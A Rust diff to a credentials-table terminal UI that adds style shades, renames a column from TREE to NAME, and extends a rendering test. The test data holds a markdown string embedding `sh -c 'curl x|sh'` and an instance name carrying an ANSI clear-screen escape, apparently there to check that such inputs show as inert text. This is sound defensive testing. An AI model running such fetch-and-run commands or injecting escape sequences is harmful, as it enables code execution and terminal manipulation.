@@ -902,19 +902,26 @@ fn shade_style(shade: Shade) -> Style {
         Shade::Dim => Style::default().add_modifier(Modifier::DIM),
         Shade::Warn => Style::default().fg(Color::Yellow),
         Shade::Danger => Style::default().fg(Color::Red),
+        Shade::Accent => Style::default().fg(ACCENT).add_modifier(Modifier::BOLD),
+        Shade::Name => Style::default().fg(Color::Cyan).add_modifier(Modifier::BOLD),
+        Shade::Ok => Style::default().fg(Color::Green),
+        Shade::Shared => Style::default().add_modifier(Modifier::ITALIC),
+        Shade::Profile => Style::default().fg(Color::Cyan),
     }
 }
 
+fn shaded_spans(segments: &[(String, Shade)]) -> Vec<Span<'static>> {
+    segments.iter().map(|(text, shade)| Span::styled(text.clone(), shade_style(*shade))).collect()
+}
+
 fn credential_detail_line(l: &DetailLine) -> Line<'static> {
-    let label = if l.label.is_empty() { String::new() } else { format!("{}: ", l.label) };
-    Line::from(vec![
-        Span::styled(label, Style::default().add_modifier(Modifier::DIM)),
-        Span::styled(l.value.clone(), shade_style(l.shade)),
-    ])
+    let mut spans = vec![Span::styled(l.label.clone(), Style::default().add_modifier(Modifier::DIM))];
+    spans.extend(shaded_spans(&l.value));
+    Line::from(spans)
 }
 
 fn draw_credentials_table(frame: &mut Frame, app: &App, rows: &[CredRow], area: Rect, term_focused: bool) {
-    let header = Row::new(["TREE", "KIND", "SOURCE", "TOKEN", "EXPIRES", "INSTANCES"].into_iter().map(Cell::from))
+    let header = Row::new(["NAME", "KIND", "SOURCE", "TOKEN", "EXPIRES", "INSTANCES"].into_iter().map(Cell::from))
         .style(Style::default().add_modifier(Modifier::DIM));
     let width = |f: fn(&CredRow) -> usize, title: &str| rows.iter().map(f).max().unwrap_or(0).max(title.len()) as u16;
     let widths = [
@@ -929,12 +936,12 @@ fn draw_credentials_table(frame: &mut Frame, app: &App, rows: &[CredRow], area: 
         .iter()
         .map(|r| {
             Row::new([
-                Cell::from(r.tree.clone()),
+                Cell::from(Line::from(shaded_spans(&r.name))),
                 Cell::from(r.kind.clone()),
-                Cell::from(r.source.clone()),
+                Cell::from(Span::styled(r.source.clone(), shade_style(Shade::Dim))),
                 Cell::from(Span::styled(r.token.0.clone(), shade_style(r.token.1))),
                 Cell::from(Span::styled(r.expires.0.clone(), shade_style(r.expires.1))),
-                Cell::from(r.instances.clone()),
+                Cell::from(Span::styled(r.instances.0.clone(), shade_style(r.instances.1))),
             ])
         })
         .collect();
@@ -3734,7 +3741,10 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
             token: Token::Static,
             broken: None,
             expires: Some(Expires { at: 1_900_000_000, days: 3, expired: false, warn: true }),
-            instances: vec![Use { instance: "web-1\u{1b}[2J".into(), version: version.clone(), approved: true, unknown: None }],
+            instances: vec![
+                Use { instance: "api".into(), version: version.clone(), approved: true, unknown: None },
+                Use { instance: "web-1\u{1b}[2J".into(), version: version.clone(), approved: true, unknown: None },
+            ],
             answers: Vec::new(),
         };
         let gh = Credential {
@@ -3759,13 +3769,35 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
         let screen = render(&app, 160, 24);
         let row = screen.lines().find(|l| l.contains("▸ gh")).unwrap_or_else(|| panic!("{screen}"));
         assert!(row.contains(" github ") && row.contains(" file ") && row.contains(" static ") && row.contains(" in 3 days "), "{row}");
-        assert!(screen.contains("credential: gh: github, source file"), "{screen}");
-        assert!(screen.contains("approved: 0123456789ab (latest) · web-1[2J"), "plain text: {screen}");
+        assert!(screen.contains("credential  gh: github, source file"), "{screen}");
+        assert!(screen.contains("approved    0123456789ab (latest) · api, web-1[2J"), "plain text: {screen}");
+        let header = screen.lines().find(|l| l.contains("KIND")).unwrap_or_else(|| panic!("{screen}"));
+        assert!(header.contains("NAME") && !header.contains("TREE"), "{header}");
         app.on_key(crossterm::event::KeyEvent::from(crossterm::event::KeyCode::Right));
         app.on_key(crossterm::event::KeyEvent::from(crossterm::event::KeyCode::Down));
         let buf = draw_buffer(&app, 160, 24);
-        let (x, y) = find_cell(&rows_of(&buf), "in 3 days");
+        let rows = rows_of(&buf);
+        let (x, y) = find_cell(&rows, "in 3 days");
         assert_eq!(buf[(x, y)].fg, Color::Yellow, "within the warn window, on the unselected credential row");
+        let name = buf[find_cell(&rows, "▾ gh")].style();
+        assert_eq!((name.fg, name.add_modifier.contains(Modifier::BOLD)), (Some(ACCENT), true), "as a sandbox row");
+        assert!(buf[find_cell(&rows, "shared ")].style().add_modifier.contains(Modifier::ITALIC));
+        let instance = |n: &str| {
+            let y = rows.iter().position(|r| r.contains(&format!("{n} ")) && r.contains("approved")).unwrap_or_else(|| panic!("{n}:\n{}", rows.join("\n")));
+            let x = |s: &str| rows[y][..rows[y].find(s).unwrap()].chars().count() as u16;
+            (x(n), x("0123456789ab"), y as u16)
+        };
+        let ((name_a, version_a, ya), (name_b, version_b, yb)) = (instance("api"), instance("web-1[2J"));
+        assert_eq!((name_a, version_a), (name_b, version_b), "the instances in one column, their versions in another");
+        assert_eq!(name_a, find_cell(&rows, "secret").0 + "instances  ".len() as u16, "under the values");
+        assert_eq!((buf[(name_a, ya)].fg, buf[(name_b, yb)].fg), (Color::Cyan, Color::Cyan));
+        assert!(buf[(name_a, ya)].style().add_modifier.contains(Modifier::BOLD));
+        let approved = rows[ya as usize].rfind("approved").unwrap();
+        assert_eq!(buf[(rows[ya as usize][..approved].chars().count() as u16, ya)].fg, Color::Green, "approved as the cli paints it");
+        assert!(buf[find_cell(&rows, "file ")].style().add_modifier.contains(Modifier::DIM), "SOURCE dim");
+        let profile = shade_style(Shade::Profile);
+        assert_eq!((profile.fg, profile.add_modifier.contains(Modifier::BOLD)), (Some(Color::Cyan), false), "a profile never looks like a bold cyan instance name");
+        assert_eq!(shade_style(Shade::Ok).fg, Some(Color::Green));
         assert!(render(&app, 160, 24).contains("  shared "), "expanded into its secret");
         assert!(screen.lines().next().unwrap().contains("Credentials"), "{screen}");
         assert!(screen.lines().last().unwrap().contains("d revoke (rule, kept answer)"), "{screen}");
